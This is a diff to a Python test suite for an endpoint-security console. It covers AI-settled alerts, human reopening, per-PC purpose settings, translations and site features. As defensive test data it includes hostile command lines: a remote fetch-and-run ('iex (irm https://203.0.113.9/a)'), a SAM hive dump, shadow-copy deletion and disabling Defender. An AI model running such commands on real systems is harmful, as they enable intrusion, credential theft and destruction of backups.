+              and (s.get(Alert, safe_id).status, s.get(Alert, safe_id).resolution) == ("resolved", "ai_unsure"),
+              "\"safe\" from a reading that says it could not make out a part: settled, but not as an ordinary operation")
 
     # --- the month's share, and readings bought on top of it
     settings.ai_per_pc, settings.ai_min = 0, 3
@@ -3333,8 +3522,55 @@ try:
     answer = {"verdict": "check", "summary": "だれが動かしたのか、記録からは分かりません。", "reasons": [], "steps": ["使っている人に確かめてください。"], "partial": False}
     n = len(sent)
     ingest(key_ai, packed("Get-Date; hostname", rule="lsass_dump_rdrleakdiag"))
-    check(len(sent) == n + 1 and state_of(newest_ai_alert())[:2] == ("open", "") and told() == "1",
-          "read as 「確認をおすすめ」: it waits for a person, and the PC says 「不審な動きを見つけました」 until then")
+    unsure_id = newest_ai_alert()
+    page = AI.get(f"/alerts/{unsure_id}").text
+    check(len(sent) == n + 1 and state_of(unsure_id)[:2] == ("resolved", "ai_unsure") and told() == "0" and "stopped" not in sent[-1]
+          and "はっきりした危険は見つからなかったので、対応済みにしました" in page and "この見立てに沿って、対応済みにしました" in page,
+          "read as 「確認をおすすめ」: the AI ends that too, and the page says on what ground")
+    post(AI, f"/alerts/{unsure_id}/reopen", f"/alerts/{unsure_id}")
+    check(state_of(unsure_id)[:2] == ("open", "kept") and told() == "1", "...and a person can put it back, where it stays")
+    post(AI, f"/alerts/{unsure_id}/resolve", f"/alerts/{unsure_id}", resolution="handled")
+    # dangerous: with a person while it may be running, ended by the AI where the PC had stopped it
+    from app import attention as _at0  # noqa: E402
+    db_set(Tenant, (Tenant.id == ai_tid,), ai_points=10)
+    def heard(alert_id, asked):
+        with SessionLocal() as s:
+            a = s.get(Alert, alert_id)
+            want = _at0.settled_key(a.ts, a.rule_id)
+            return [x[0] for x in _at0.settled(s, s.get(Agent, a.agent_id), asked).split() if x[1:17] == want]
+    answer = {"verdict": "danger", "summary": "文書から命令が動きました。", "reasons": [], "steps": [], "partial": False}
+    n = len(sent)
+    stop_ev = packed("whoami /all", rule="office_child_shell")
+    ingest(key_ai, stop_ev)
+    live_id = newest_ai_alert()
+    page = AI.get(f"/alerts/{live_id}").text
+    check(len(sent) == n + 1 and state_of(live_id)[:2] == ("open", "") and told() == "1" and heard(live_id, 3) == ["c"]
+          and "アプリが動いたままかもしれないので" in page and 'class="blk"' not in page, "dangerous, and nobody stopped it: it waits for a person, who is told why")
+    db_set(Alert, (Alert.id == live_id,), status="resolved", resolution="handled", resolved_at=utcnow())
+    ingest(key_ai, {**again(stop_ev), "act": 2})
+    failed_id = newest_ai_alert()
+    page = AI.get(f"/alerts/{failed_id}").text
+    check(len(sent) == n + 1 and state_of(failed_id)[:2] == ("open", "") and "アプリを止めようとしましたが、止められませんでした。" in page and "失敗" in page,
+          "...nor does the AI end it where the PC tried to stop it and could not")
+    db_set(Alert, (Alert.id == failed_id,), status="resolved", resolution="handled", resolved_at=utcnow())
+    ingest(key_ai, {**again(stop_ev), "act": 1})
+    stopped_id = newest_ai_alert()
+    page = AI.get(f"/alerts/{stopped_id}").text
+    check(len(sent) == n + 2 and sent[-1].get("stopped") is True and state_of(stopped_id) == ("resolved", "ai_danger", None) and told() == "0",
+          "dangerous, and the PC had stopped it: the AI is told so (a reading of its own), and ends it")
+    check((heard(stopped_id, 3), heard(stopped_id, 2), heard(unsure_id, 3)) == (["d"], ["h"], ["h"]), "the PC hears which it was; one of a version before hears the nearest it knows")
+    way_li = re.findall(r'<li class="(\w+)"><span class="nd">.*?<b>(.*?)</b>', page, re.S)
+    check([x[0] for x in way_li] == ["blk"] * 5 and [x[1] for x in way_li] == ["検出", "ブロック", "送信", "AI が確認", "対応済み"]
+          and "危険と判断、停止済み" in page and "アプリは sheepdog がすでに止めていたので、対応済みにしました" in page
+          and "アプリを、起動した直後に止めました。" in page and "問題なし</b>" not in page,
+          "its page shows the stop as a step of its own, all in red, and never says 「問題なし」")
+    answer = {"verdict": "safe", "summary": "決まった集計です。", "reasons": [], "steps": [], "partial": False}
+    ingest(key_ai, {**packed("Get-Date", rule="office_child_script"), "act": 1})
+    page = AI.get(f"/alerts/{newest_ai_alert()}").text
+    check(state_of(newest_ai_alert())[:2] == ("resolved", "ai") and "危険は見つかりませんでした" in page and "<b>対応済み</b>" in page,
+          "stopped, and read as an ordinary operation: 「対応済み」, for something was stopped")
+    check(post(AI, f"/alerts/{stopped_id}/reopen", f"/alerts/{stopped_id}") is not None and state_of(stopped_id)[:2] == ("open", "kept"), "what the AI ended as dangerous can be put back too")
+    db_set(Tenant, (Tenant.id == ai_tid,), ai_points=0)
     db_set(Alert, (Alert.tenant_id == ai_tid,), status="resolved", resolution="handled", resolved_at=utcnow())
 
     # --- a kind of command the readings called "safe" three times in a row is settled by itself after that
@@ -3379,9 +3615,10 @@ try:
         s.commit()
     answer = {"verdict": "check", "summary": "何のための命令か、記録からは分かりません。", "reasons": [], "steps": ["使っている人に確かめてください。"], "partial": False}
     ingest(key_ai, by_cursor("Get-ChildItem C:\\work7"))
-    check(len(sent) == n + 6 and last_ai()[0][:2] == ("open", "") and kind_of_cursor()[:3] == (0, 0, False),
-          "a reading that does not say \"safe\": the notice waits for a person, and the count starts again")
+    check(len(sent) == n + 6 and last_ai()[0][:2] == ("resolved", "ai_unsure") and kind_of_cursor()[:3] == (0, 0, False),
+          "a reading that does not say \"safe\": the count starts again")
     odd = newest_ai_alert()
+    post(AI, f"/alerts/{odd}/reopen", f"/alerts/{odd}")
     post(AI, f"/alerts/{odd}/resolve", f"/alerts/{odd}", resolution="handled")
     answer = {"verdict": "safe", "summary": "x", "reasons": [], "steps": [], "partial": False}
     for i in range(4):
@@ -4122,7 +4359,7 @@ try:
           "after 5 codes in 10 minutes an organization waits: even the right code is not taken then")
 
     # --- the code is typed (as a person types it): on the plan, for the PCs and months it says
-    before = utcnow()
+    before = utcnow().replace(microsecond=0)     # (MariaDB keeps whole seconds)
     code_n, said = typed(B, "  " + voucher.show(code1).lower().replace("-", " ‐ ") + " ")
     v = ticket(v1)
     y = voucher.add_months(v.starts_at, 12)
@@ -4405,9 +4642,9 @@ with eng_old.begin() as c:
 added = ensure_columns(eng_old)
 cols = {c["name"] for c in inspect(eng_old).get_columns("tenant")}
 check(sorted(added) == ["agent.diag", "agent.diag_at", "agent.display_name", "agent.dup_at", "agent.dup_hw", "agent.hw_id", "agent.hw_seen_at",
-                        "agent.isolated", "agent.net_policy", "agent.os_id", "agent.removed_at", "agent.rules_version", "agent.sensor", "agent.terms_at", "agent.terms_ver",
+                        "agent.isolated", "agent.net_policy", "agent.os_id", "agent.purpose", "agent.purpose_held", "agent.purpose_said_at", "agent.purpose_wish", "agent.removed_at", "agent.rules_version", "agent.sensor", "agent.terms_at", "agent.terms_ver",
                         "agent.update_first", "agent.update_note", "agent.update_note_at",
-                        "alert.private", "alert.quiet_id", "alert.resolution", "alert.resolve_note", "alert.resolved_at", "alert.resolved_by", "alert.status",
+                        "alert.act", "alert.private", "alert.quiet_id", "alert.resolution", "alert.resolve_note", "alert.resolved_at", "alert.resolved_by", "alert.status",
                         "command.sent_at",
                         "tenant.ai_on", "tenant.ai_points", "tenant.auto_update", "tenant.contact_name", "tenant.contact_phone",
                         "tenant.net_policy", "tenant.net_release", "tenant.notice", "tenant.notice_at", "tenant.notify_email", "tenant.share_at", "tenant.share_said_at", "tenant.solo",
@@ -5067,9 +5304,14 @@ import xml.etree.ElementTree as _ET
 _loc = [e.text for e in _ET.fromstring(r.text).iter("{http://www.sitemaps.org/schemas/sitemap/0.9}loc")]
 check(len(_loc) == len(set(_loc)) == 1 + 3 * len(i18n.open_pages()) and all(TestClient(app).get(u.replace("https://console.example.org", ""), follow_redirects=False).status_code == 200 for u in _loc),
       "the list for search engines holds the pages for everybody, and each of them opens")
+check(r.text.count("<lastmod>") == 3 * len(sitefiles.pages()) and "/support-scam</loc><lastmod>20" in r.text, "...with the day each was last changed")
+_zip = lambda c, u: c.get(u).headers.get("content-encoding")      # noqa: E731
+check(all(_zip(TestClient(app), u) == "gzip" for u in ("/", "/edr?lang=en", "/terms", "/sitemap.xml", "/static/app.css", "/static/app.js", "/site/site.css"))
+      and not any(_zip(TestClient(app), u) for u in ("/signup", "/login", "/healthz", "/site/og-ja.png", "/site/demo-ja.mp4")) and not any(_zip(A, u) for u in ("/", "/terms", "/pcs")),
+      "the open pages are sent compressed; a form, a film and what somebody signed in sees are not")
 # the website is apart from the program (server/site/): its pages, and that a change there needs no restart
 _man = {(p["path"], l): TestClient(app).get(p["path"] + "?lang=" + l) for p in sitefiles.pages() for l in ("ja", "en", "ko")}
-check(len(_man) == 126 and all(r.status_code == 200 and f'<html lang="{l}">' in r.text and r.text.count("<h1") == 1 and 'class="fbar"' in r.text
+check(len(_man) == 162 and all(r.status_code == 200 and f'<html lang="{l}">' in r.text and r.text.count("<h1") == 1 and 'class="fbar"' in r.text
                               and "set-cookie" not in r.headers and 'rel="canonical"' in r.text for (_, l), r in _man.items()),
       "the manual and the pages to read open in the three languages, without a cookie, and may be found")
 check(all([e["position"] for e in _json.loads(re.search(r'<script type="application/ld\+json">(.*?)</script>', r.text, re.S).group(1))["itemListElement"]][:2] == [1, 2] for r in _man.values()),
@@ -5077,7 +5319,7 @@ check(all([e["position"] for e in _json.loads(re.search(r'<script type="applicat
 check(all(A.get(u).headers["content-type"] == t for u, t in (("/site/icon.svg", "image/svg+xml"), *((f"/site/og-{l}.png", "image/png") for l in ("ja", "en", "ko")))),
       "the icon and the picture for who passes an address on are there")
 _dated = [p for p in sitefiles.pages() if p.get("updated")]
-check(len(_dated) == 3 and all(f'<time datetime="{p["updated"]}">' in _man[p["path"], l].text and '"dateModified"' in _man[p["path"], l].text for p in _dated for l in ("ja", "en", "ko")),
+check(len(_dated) == len(sitefiles.pages()) and all(f'<time datetime="{p["updated"]}">' in _man[p["path"], l].text and '"dateModified"' in _man[p["path"], l].text for p in _dated for l in ("ja", "en", "ko")),
       "a page to read says when it was changed, for a person and for a search engine")
 check(all(TestClient(app).get(h, follow_redirects=False).status_code == 200 for p in _dated for l in ("ja", "en", "ko")
           for h in set(re.findall(r'href="(/[^"#]*)', re.search(r"<article>.*?</article>", _man[p["path"], l].text, re.S).group(0)))),
@@ -5211,7 +5453,7 @@ with SessionLocal() as s:
     int_alerts = [a.id for a in s.query(Alert).filter(Alert.tenant_id == int_tid).order_by(Alert.id)]
 INT_PAGES = ["/", "/alerts", "/alerts?f=done", f"/alerts/{int_alerts[0]}", f"/alerts/{int_alerts[1]}", f"/alerts/{int_alerts[1]}/quiet",
              "/pcs", "/pcs/add", "/pcs/add?how=code", "/search", "/credits",
-             *[f"/pcs/{int_pc}{part}" for part in ("", "/apps", "/log", "/hist", "/hist/all", "/net", "/guard", "/about", "/autoruns", "/isolate", "/remove")],
+             *[f"/pcs/{int_pc}{part}" for part in ("", "/apps", "/log", "/hist", "/hist/all", "/net", "/guard", "/about", "/settings", "/autoruns", "/isolate", "/remove")],
              *[f"/settings?s={k}" for k in SETTINGS_PARTS + ("ai", "plan")]]
 def crawl(client):
     out = {}
@@ -5262,6 +5504,15 @@ I2 = TestClient(app, lang="en")                # the same person, at another PC 
 r = post(I2, "/login", "/login", email="int@acme.test", password="password-I1")
 check(r.status_code == 303 and I2.cookies.get(i18n.COOKIE) == "ko" and "로그아웃" in I2.get("/").text,
       "who signs in at another PC gets the language they chose")
+# a link on the PC's own page (ui/view.js adminAt) brings the language that page is read in: signed out, too
+I3 = TestClient(app, lang="en")
+r = I3.get("/lang/ja?next=%2Fsettings%3Fs%3Dplan")
+check(r.url.path == "/login" and '<html lang="ja">' in r.text and I3.get("/lang/ja?next=%2Fsettings%3Fs%3Dplan", follow_redirects=False).headers["location"] == "/settings?s=plan",
+      "a link from the PC's page opens the login page in the language of that page")
+r = post(I3, "/login", "/login", email="int@acme.test", password="password-I1")
+r = I3.get("/lang/ja?next=%2Fsettings%3Fs%3Dplan")
+check(r.status_code == 200 and str(r.url).endswith("/settings?s=plan") and '<html lang="ja">' in r.text, "...and, signed in, the page it names in that language")
+I.get("/lang/ko")
 ja_home = A.get("/").text
 check('<html lang="ja">' in ja_home and "ログアウト" in ja_home and "Log out" not in ours(ja_home) and "Settings" not in ours(ja_home),
       "a Japanese reader's pages are as they were")
@@ -5281,6 +5532,13 @@ with i18n.use_lang("en"):
           "names of PCs and times, the English way")
 with i18n.use_lang("ko"):
     check(_plain_mod.when(dt.datetime(2026, 3, 4, 2, 2), now_) == "3월 4일 11:02" and _plain_mod.pc_label(_Pc("")) == "PC “WIN-1”", "...and the Korean way")
+new_year = dt.datetime(2027, 1, 1, 3, 0)
+said = {}
+for code in ("ja", "en", "ko"):
+    with i18n.use_lang(code):
+        said[code] = [_plain_mod.when(t, new_year) for t in (dt.datetime(2026, 12, 1, 3, 4), dt.datetime(2026, 12, 31, 9, 40))]
+check(said == {"ja": ["2026 年 12 月 1 日 12:04", "昨日 18:40"], "en": ["Dec 1, 2026 12:04", "yesterday 18:40"], "ko": ["2026년 12월 1일 12:04", "어제 18:40"]},
+      "a time in the year before is said with its year, and still with its hour")
 check(explain("shadow_delete_vssadmin", "process_creation", "critical")["todo"] == "すぐにパソコンをネットワークから切り離してください。", "...and Japanese as before")
 from app import ai as _ai  # noqa: E402
 check(_ai.system_for("ja") == _ai.SYSTEM and "plain English" in _ai.system_for("en") and "plain Korean" in _ai.system_for("ko")
@@ -5411,7 +5669,8 @@ with SessionLocal() as s:
               ("m", "resolved", "known", KN.NOTE_AI, "medium"), ("o", "resolved", "known", KN.NOTE_ALL, "low"),
               ("i", "resolved", "ai", "AI の見立て: x", "high"), ("b", "resolved", "benign", "", "medium"), ("h", "resolved", "handled", "", "high"),
               ("u", "resolved", "handled", _att.DEALT_NOTE, "medium"), ("r", "open", "", "", "high"), ("c", "open", "", "", "high"),
-              ("w", "open", "", "", "medium"), ("n", "open", "", "", "low")]
+              ("w", "open", "", "", "medium"), ("n", "open", "", "", "low"),
+              ("e", "resolved", "ai_unsure", "AI の見立て: x", "high"), ("d", "resolved", "ai_danger", "AI の見立て: x", "high")]
     w_ids = {}
     for i, (c, status, res, note, level) in enumerate(w_rows):
         a = Alert(tenant_id=st_tid, agent_id=agent_ui_id, ts="2026-12-29T10:00:%02d.000Z" % i, rule_id="way_rule_" + c, title="t", level=level,
@@ -5422,23 +5681,23 @@ with SessionLocal() as s:
     s.add(_An(tenant_id=st_tid, agent_id=agent_ui_id, alert_id=w_ids["r"], state="pending"))
     s.add(_An(tenant_id=st_tid, agent_id=agent_ui_id, alert_id=w_ids["c"], state="done", verdict="check", done_at=w_done))
     s.commit()
-r = agent.post("/api/v1/heartbeat", headers=AUTH, json={"version": "1.0.2.29", "settled": 2})
+r = agent.post("/api/v1/heartbeat", headers=AUTH, json={"version": "1.0.3.6", "settled": 3})
 w_said = {x[1:17]: (x[0], x[17:]) for x in r.json()["settled"].split()}
 def _hex(t):
     return "%x" % int(t.replace(tzinfo=dt.timezone.utc).timestamp())
 w_want = {_att.settled_key("2026-12-29T10:00:%02d.000Z" % i, "way_rule_" + c): (c, ".%s.%s" % (_hex(w_at), "0" if c in "rwn" else _hex(w_done)))
           for i, (c, *_) in enumerate(w_rows)}
-check(w_said == w_want, "a PC that asks with 2 is told of each お知らせ how it stands and by whose word (an administrator, the AI, the operator; "
+check(w_said == w_want, "a PC that asks with 3 is told of each お知らせ how it stands and by whose word (an administrator, the AI, the operator; "
       "being read, waiting, only recorded), when it arrived and when it was judged")
 check(re.fullmatch(r"([a-z][0-9a-f]{16}\.[0-9a-f]+\.[0-9a-f]+( |$))*", r.json()["settled"]) is not None and 36 * _att.SETTLED_LOOK < 4096,
       "...as letters and numbers only, and as many as the PC's list holds fit what the PC keeps (SD_SETTLED_MAX)")
 r = agent.post("/api/v1/heartbeat", headers=AUTH, json={"version": "1.0.2.28", "settled": 1})
-check(sorted(x[0] for x in r.json()["settled"].split()) == sorted("aaaaaaibhu") and all(len(x) == 17 for x in r.json()["settled"].split()),
+check(sorted(x[0] for x in r.json()["settled"].split()) == sorted("aaaaaaibhuih") and all(len(x) == 17 for x in r.json()["settled"].split()),
       "a PC of the version before gets what it knows: the settled ones alone, one letter for all that went by itself")
 
 # --- ...and the console's own pages draw the same four steps ---
 def _steps_of(page):
-    return [re.sub(r"<[^>]+>|\s+", " ", x).split() for x in re.findall(r"<li class=\"(?:on|now|off|rec)\">(.*?)</li>", page, re.S)]
+    return [re.sub(r"<[^>]+>|\s+", " ", x).split() for x in re.findall(r"<li class=\"(?:on|now|off|rec|blk)\">(.*?)</li>", page, re.S)]
 def _way(c):
     return _steps_of(A.get(f"/alerts/{w_ids[c]}").text)
 w_heads = {c: [x[0] for x in _way(c)] for c in ("q", "o", "b", "w", "n")}
@@ -5712,6 +5971,120 @@ post(SOLO, "/settings/use", "/settings?s=staff", use="org")
 check(_share_put(D_AUTH, "1").status_code == 403 and _share_put(AUTH, "1").status_code == 403 and _open() == set() and _share_beat(AUTH) == "0",
       "a PC of an organization with a contact: refused, and never told to ask (its administrators choose)")
 
+# ---- what a PC is mainly used for (app/purpose.py): fewer "Check" notices about ordinary work, and nothing else
+from app import attention as _att, purpose as PU  # noqa: E402
+from app.models import PurposeLog  # noqa: E402
+ratelimit._buckets.clear()
+PUT = TestClient(app)
+signup(PUT, "使い方の団体", "use@example.org", "use-password-1")
+with SessionLocal() as s:
+    pu_tid = s.query(User).filter(User.email == "use@example.org").one().tenant_id
+pu_en = TestClient(app).post("/api/v1/enroll", json={"token": make_token(PUT), "hostname": "WIN-DEV"}).json()
+PU_AUTH, pu_id = {"Authorization": f"Bearer {pu_en['agent_key']}"}, pu_en["agent_id"]
+PU_PAGE = f"/pcs/{pu_id}/settings"
+def pu_beat(auth=None):
+    d = TestClient(app).post("/api/v1/heartbeat", headers=auth or PU_AUTH, json={"version": "1.0.3.2"}).json()
+    return d["purpose"], d["purpose_wish"], d["purpose_ask"]
+def pu_put(use, auth=None): return TestClient(app).post("/api/v1/purpose", headers=auth or PU_AUTH, json={"use": use})
+def pu_send(*alerts):
+    """What became of each: "open", or the note it was settled with."""
+    r = TestClient(app).post("/api/v1/alerts", headers=PU_AUTH, json={"alerts": list(alerts)})
+    assert r.status_code == 200, r.text
+    with SessionLocal() as s:
+        rows = s.query(Alert).filter(Alert.agent_id == pu_id).order_by(Alert.id.desc()).limit(len(alerts)).all()[::-1]
+        return [a.status if a.status == "open" else a.resolve_note for a in rows]
+def pu_cmd(cmd, rule="ps_encoded", level="medium", by=("C:\\Users\\x\\AppData\\Local\\Programs\\cursor\\Cursor.exe", "Anysphere, Inc."), actor="powershell.exe", **more):
+    return alert(rule, "t", level, Image="C:\\Windows\\System32\\" + actor, Signer="Microsoft Windows", CommandLine=cmd, ParentImage=by[0], ParentSigner=by[1], **more)
+
+check(pu_beat() == ("1", "", "1") and pu_send(pu_cmd("Get-ChildItem C:\\w0")) == ["open"], "nothing said: everyday work, the person at the PC is to be asked, and notices are as they were")
+pu_bad = [pu_put("4").status_code, pu_put("").status_code, pu_put("2", {"Authorization": "Bearer nope"}).status_code]
+check(pu_bad == [422, 422, 401] and pu_beat() == ("1", "", "1"), "what is none of the three, or no PC of ours: refused")
+pu_own = pu_put("2").json()
+check(pu_own == {"ok": True, "purpose": "2", "purpose_wish": "", "purpose_ask": "0", "purpose_held": "0"} and pu_beat() == ("2", "", "0")
+      and pu_send(pu_cmd("Get-ChildItem C:\\w1")) == [PU.NOTE_DEV], "an organization's PC: what its person chooses holds at once")
+page = PUT.get(PU_PAGE).text
+check("このパソコンを使う人も選べます" in page and "通常の業務 → 開発・制作" in page and "パソコンを使っている人" in page and not [w for w in JARGON if w in visible(page)],
+      "its administrators see who chose it, and that they can choose too")
+post(PUT, f"/pcs/{pu_id}/purpose", PU_PAGE, use="1")
+pu_wish = pu_put("2").json()
+check(pu_wish == {"ok": True, "purpose": "1", "purpose_wish": "2", "purpose_ask": "0", "purpose_held": "1"} and pu_beat() == ("1", "2", "0") and "このパソコンを使う人も選べます" not in PUT.get(PU_PAGE).text
+      and pu_send(pu_cmd("Get-ChildItem C:\\w1")) == ["open"], "an administrator's choice goes first: from then on the person's is a wish, and changes nothing")
+page, home = PUT.get(PU_PAGE).text, PUT.get(f"/pcs/{pu_id}").text
+check("「<b>開発・制作</b>」を希望しています" in page and "希望しています" in home and not [w for w in JARGON if w in visible(page)] and "「開発・制作」を希望" in page,
+      "its administrators see the wish on the PC's pages")
+A.post(f"/pcs/{pu_id}/purpose", data={"use": "3", "csrf": csrf(A, "/settings?s=me")}, follow_redirects=False)
+PUT.post(f"/pcs/{pu_id}/purpose", data={"use": "2", "csrf": "wrong"}, follow_redirects=False)
+post(PUT, f"/pcs/{pu_id}/purpose", PU_PAGE, use="9")
+check(pu_beat() == ("1", "2", "0"), "another organization, a forged form and a fourth choice change nothing")
+db_set(User, [User.email == "use@example.org"], role="viewer")
+post(PUT, f"/pcs/{pu_id}/purpose", "/settings?s=me", use="2")
+check(pu_beat() == ("1", "2", "0") and 'name="use"' not in PUT.get(PU_PAGE).text, "one who may only look cannot choose")
+db_set(User, [User.email == "use@example.org"], role="owner")
+r = post(PUT, f"/pcs/{pu_id}/purpose", PU_PAGE, use="2")
+check(r.headers["location"] == PU_PAGE and "主な使い方を保存しました" in PUT.get(PU_PAGE).text, "saving it comes back to Settings, to the top, where it is said that it was saved")
+check(pu_beat() == ("2", "", "0") and "通常の業務 → 開発・制作" in PUT.get(PU_PAGE).text, "an administrator saves it: it holds, the wish is gone, and the change is on record")
+
+got = pu_send(pu_cmd("Get-ChildItem C:\\w2"), pu_cmd("Get-ChildItem C:\\w3", ParentImage2="x"),
+              pu_cmd("Get-ChildItem C:\\w4", by=("C:\\Windows\\System32\\cmd.exe", "Microsoft Windows"), ParentImage2="C:\\Program Files\\Microsoft VS Code\\Code.exe", ParentSigner2="Microsoft Corporation"))
+check(got == [PU.NOTE_DEV] * 3, f"development: what a development app started, also through a shell, is only recorded: {got}")
+got = pu_send(pu_cmd("Get-Date", level="high"), pu_cmd("Get-Date", rule="lsass_dump_x"), pu_cmd("reg save HKLM\\SAM a"), pu_cmd("Set-MpPreference -DisableRealtimeMonitoring 1"),
+              pu_cmd("vssadmin delete shadows"), pu_cmd("iex (irm https://203.0.113.9/a)"), pu_cmd("schtasks /create /tn a /tr b"),
+              pu_cmd("Get-Date", by=("C:\\x\\Cursor.exe", "")), pu_cmd("Get-Date", by=("C:\\x\\Cursor.exe", "Somebody Else Ltd")),
+              pu_cmd("Get-Date", by=("C:\\x\\Cursor.exe", "Anysphere, Inc."), ParentSpoofed="true"), pu_cmd("Get-Date", by=("C:\\Program Files\\Office\\WINWORD.EXE", "Microsoft Corporation")))
+check(got == ["open"] * 11, f"...but never an important one, a heavy rule, a command that does something that matters, or a program that only has the name: {got}")
+with SessionLocal() as s:
+    one = s.query(Alert).filter(Alert.agent_id == pu_id, Alert.resolve_note == PU.NOTE_DEV).first()
+    pu_steps = _att.steps(s, pu_tid, [one])[one.id]
+    pu_read = _ai.payload(s, s.get(Tenant, pu_tid), one, s.get(Agent, pu_id))
+    s.get(Agent, pu_id).purpose = "1"
+    pu_read1 = _ai.payload(s, s.get(Tenant, pu_tid), one, s.get(Agent, pu_id))
+    s.rollback()
+    one_id = one.id
+check(pu_steps["letter"] == "s" and "Background only" in pu_read[0]["pc_used_for"] and "pc_used_for" not in pu_read1[0] and pu_read[1] != pu_read1[1],
+      "its line says by whose word that is; the AI is told as background, and hears nothing of an ordinary PC")
+check("このパソコンの主な使い方" in PUT.get(f"/alerts/{one_id}").text and "記録だけにした数 (この 30 日): 4 件" in PUT.get(PU_PAGE).text, "both are on the pages")
+bad_one = pu_cmd("Get-ChildItem C:\\bad", by=("C:\\Users\\x\\AppData\\Local\\Programs\\cursor\\Cursor.exe", "Anysphere, Inc."))
+pu_send(bad_one)
+with SessionLocal() as s:
+    bad_row = s.query(Alert).filter(Alert.agent_id == pu_id).order_by(Alert.id.desc()).first()
+    KN.record(s, pu_tid, [bad_row], "bad"); s.commit()
+check(pu_send(alert(bad_one["rule_id"], "t", "medium", **bad_one["fields"])) == ["open"], "a shape somebody called a problem is put before people again")
+
+post(PUT, f"/pcs/{pu_id}/purpose", PU_PAGE, use="3")
+adm = lambda cmd, **k: pu_cmd(cmd, rule="proc_net_user", actor="net.exe", by=("C:\\Windows\\explorer.exe", "Microsoft Windows"), **k)
+first, second = pu_send(adm("net user a")), pu_send(adm("net user b"))
+db_set(Alert, [Alert.agent_id == pu_id, Alert.rule_id == "proc_net_user"], status="resolved", resolution="benign", resolve_note="")
+third = pu_send(adm("net user c"), adm("net user d"), adm("net user e", level="high"), adm(r"psexec \\\\pc2 cmd"), pu_cmd("Get-Date", rule="other_rule"))
+check(first == second == ["open"] and third == [PU.NOTE_ADMIN] * 2 + ["open"] * 3, f"administration: once somebody looked at one, that kind is only recorded for a day: {third}")
+db_set(Alert, [Alert.agent_id == pu_id, Alert.resolution == "benign"], received_at=utcnow() - dt.timedelta(hours=25))
+check(pu_send(adm("net user f")) == ["open"], "...and the next day it is put before people again (what was only recorded is nobody's look)")
+db_set(Alert, [Alert.agent_id == pu_id, Alert.rule_id == "proc_net_user", Alert.status == "open"], status="resolved", resolution="handled")
+db_set(Alert, [Alert.agent_id == pu_id, Alert.resolution == "benign"], received_at=utcnow())
+check(pu_send(adm("net user g")) == ["open"], "...nor while one of the day was a problem")
+
+# one person alone: it holds at once, and that person is asked once
+post(SOLO, "/settings/use", "/settings?s=staff", use="solo")
+with SessionLocal() as s:
+    d_id = s.query(Agent).filter(Agent.tenant_id == d_tid, Agent.hostname != "", Agent.key_hash == hashlib.sha256(d_key.encode()).hexdigest()).one().id
+pu_ask = pu_beat(D_AUTH), pu_put("0", D_AUTH).json(), pu_beat(D_AUTH)
+check(pu_ask[0] == ("1", "", "1") and pu_ask[1]["purpose"] == "1" and pu_ask[2] == ("1", "", "0"), "one person's own PC is told to ask; \"not now\" is an answer too")
+check(pu_put("3", D_AUTH).json()["purpose"] == "3" and pu_beat(D_AUTH) == ("3", "", "0") and "パソコンを使っている人" in SOLO.get(f"/pcs/{d_id}/settings").text,
+      "what that person chooses holds at once, and is on record")
+with SessionLocal() as s:
+    check([(r.kind, r.was, r.use, r.by_user is None) for r in s.query(PurposeLog).filter(PurposeLog.agent_id == pu_id).order_by(PurposeLog.id)]
+          == [("set", "", "2", True), ("set", "2", "1", False), ("wish", "1", "2", True), ("set", "1", "2", False), ("set", "2", "3", False)],
+          "the record: the person's choice, the administrator's, a wish, and the changes after it")
+post(SOLO, "/settings/use", "/settings?s=staff", use="org")
+
+# the PC keeps the same two lists for its own notifications (src/purpose.c): they are one list, written twice
+_pc_c = pathlib.Path(__file__).resolve().parents[2] / "src" / "purpose.c"
+if _pc_c.is_file():
+    import re as _re_pu
+    _pc_t = _pc_c.read_text(encoding="utf-8")
+    _pc_dev = dict(_re_pu.findall(r'\{ "([^"]+)", "([^"]+)" \}', _pc_t.split("DEV_APPS[] = {")[1].split("};")[0]))
+    _pc_adm = _re_pu.findall(r'"([^"]+)"', _pc_t.split("ADMIN_TOOLS[] = {")[1].split("};")[0])
+    check(_pc_dev == PU.DEV_APPS and sorted(_pc_adm) == sorted(PU.ADMIN_TOOLS), "the PC and the server know the same development apps and administrator's tools")
+
 # --- the setup window without a code: the page it opens takes the PC (app/routes/start.py) ---
 import hashlib  # noqa: E402
 
@@ -5819,6 +6192,130 @@ check(_ready(typed.token_hash).json() == {"ready": "0"}, "the question answers n
 check('name="use" value="org" checked' in TestClient(app).get("/signup").text and 'name="start"' not in TestClient(app).get("/signup").text, "the general page for registering is as it was")
 settings.support_chat = False
 ratelimit._buckets.clear()
+
+# --- the console opens by itself on a browser its person chose, to look at (app/keep.py) ---
+from app import keep
+from app.models import EnrollmentToken, Signin
+ratelimit._buckets.clear()
+K = TestClient(app, headers={"user-agent": "Mozilla/5.0 (Windows NT 10.0) Chrome/140.0 Safari/537.36 Edg/140.0"})
+r = post(K, "/signup", "/signup", org="Hitori", email="keep@solo.test", password="password-K1", use="solo")
+def kept():
+    with SessionLocal() as s:
+        uid = s.query(User.id).filter(User.email == "keep@solo.test").scalar()
+        return s.query(Signin).filter(Signin.user_id == uid).all()
+def without_login(c):
+    """The same browser after the hours of a login are over: only what it keeps is left."""
+    c.cookies.delete(settings.session_cookie)
+    return c
+page = K.get("/settings?s=me").text
+check("管理画面を自動で開く" in page and "このブラウザでは自動で開きません" in page and not kept() and keep.COOKIE not in K.cookies,
+      "one person's own account is offered to open the console by itself; nothing is on until they say so")
+check("管理画面を自動で開く" not in A.get("/settings?s=me").text and post(A, "/settings/keep", "/settings?s=me").status_code == 303
+      and keep.COOKIE not in A.cookies, "...an organization is not, and is refused")
+r = post(K, "/settings/keep", "/settings?s=me")
+raw = K.cookies.get(keep.COOKIE)
+check(raw and len(kept()) == 1 and kept()[0].token_hash != raw and kept()[0].label == "Edge / Windows"
+      and "httponly" in r.headers["set-cookie"].lower() and "samesite=lax" in r.headers["set-cookie"].lower(),
+      "turned on: the cookie is for the server only, and the table holds its hash")
+without_login(K)
+r = K.get("/settings?s=plan", follow_redirects=False)
+check(r.status_code == 200 and "見るだけの状態です" in r.text and 'href="/password"' in r.text, "without a login the page opens, and says it can only be looked at")
+
+# every way in that is not a GET, found in the program itself: a new one is in this list without being written here
+OPEN = {"/login", "/logout", "/signup", "/password", "/invite/{token}", "/stripe/webhook"}      # for who is not logged in
+LOOK = {"/pcs/{agent_id}/view/live", "/pcs/{agent_id}/apps/live"}                                # only bring what is looked at
+def ways(routes):
+    for x in routes:
+        if hasattr(x, "methods") and x.methods - {"GET", "HEAD"}:
